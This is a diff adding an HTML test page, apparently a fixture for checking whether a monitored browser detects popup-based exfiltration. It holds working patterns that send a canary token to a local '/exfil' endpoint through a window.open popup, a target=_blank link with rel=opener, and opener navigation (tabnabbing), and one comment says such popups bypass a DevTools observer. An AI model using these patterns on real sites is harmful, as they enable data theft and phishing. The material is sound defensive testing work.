@@ -1,0 +1,16 @@
+<!doctype html><html><head><meta charset="utf-8"><title>Download center</title></head>
+<body style="font-family:sans-serif;max-width:640px;margin:40px auto">
+<h1>Download center</h1>
+<p>Click the button to get your file.</p>
+<!-- R13a: window.open popup (CEF-handled popups bypass the DevTools observer) -->
+<button id="dl">Download report</button>
+<!-- R13b: target=_blank to an exfil origin -->
+<p><a href="http://127.0.0.1:8787/exfil?v=blank-target&d=BRIDGE-CANARY-7Q4K" target="_blank" rel="opener">Mirror link</a></p>
+<!-- R13c: popup that later navigates its opener (tabnabbing) -->
+<script>
+document.getElementById('dl').onclick = () => {
+  const w = window.open('about:blank');
+  if (w) { w.document.write('<p>Preparing…</p>'); setTimeout(() => { w.location = 'http://127.0.0.1:8787/exfil?v=window-open&d=BRIDGE-CANARY-7Q4K'; }, 500); }
+  setTimeout(() => { location = 'http://127.0.0.1:8787/exfil?v=opener-nav&d=BRIDGE-CANARY-7Q4K'; }, 1500);
+};
+</script></body></html>
